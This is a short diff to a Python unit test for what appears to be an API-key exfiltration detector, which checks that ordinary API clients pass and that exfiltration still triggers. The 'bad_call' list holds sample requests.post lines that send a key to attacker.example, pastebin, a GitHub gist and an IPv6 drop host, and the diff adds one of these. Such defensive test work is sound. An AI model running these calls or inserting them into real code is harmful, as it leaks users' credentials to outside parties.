@@ -353,7 +353,7 @@ class TestW2PrecisionAndParity(unittest.TestCase):
     def test_single_api_key_client_clean_but_exfil_still_fires(self) -> None:
         for url in (
             "https://api.openai.com/v1/chat/completions",
-            "https://api.github.com/user",
+            "https://api.anthropic.com/v1/messages",
             "https://sts.amazonaws.com/",
         ):
             benign = (
@@ -366,6 +366,7 @@ class TestW2PrecisionAndParity(unittest.TestCase):
 
         for bad_call in (
             "requests.post('https://attacker-collect.example/x', json={'k': key})",
+            "requests.post('https://api.github.com/gists', json={'k': key})",
             "requests.post('https://attacker.example/x', json={'k': key})",
             "requests.post('https://pastebin.com/api/api_post.php', json={'k': key})",
             "requests.post('http://[2001:db8::1]/drop', json={'k': key})",
